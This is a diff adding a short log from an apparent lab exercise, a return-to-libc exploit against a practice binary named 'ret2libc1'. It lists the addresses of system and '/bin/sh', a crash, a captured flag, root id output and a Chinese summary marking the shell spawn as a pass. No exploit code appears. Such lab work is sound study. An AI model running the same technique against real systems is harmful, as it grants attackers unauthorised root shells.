@@ -1,0 +1,17 @@
+[*] system@plt = 0x8048460
+[*] /bin/sh    = 0x8048720
+[x] Starting local process '/root/lab2/targets/ex2a/ret2libc1'
+[+] Starting local process '/root/lab2/targets/ex2a/ret2libc1': pid 9347
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 14B
+[x] Receiving all data: 53B
+[+] Receiving all data: Done (53B)
+[*] Process '/root/lab2/targets/ex2a/ret2libc1' stopped with exit code -11 (SIGSEGV) (pid 9347)
+R2L1_PWNED_42
+uid=0(root) gid=0(root) groups=0(root)
+
+
+==== 结论 ====
+system('/bin/sh') 生效 : True
+RESULT: PASS
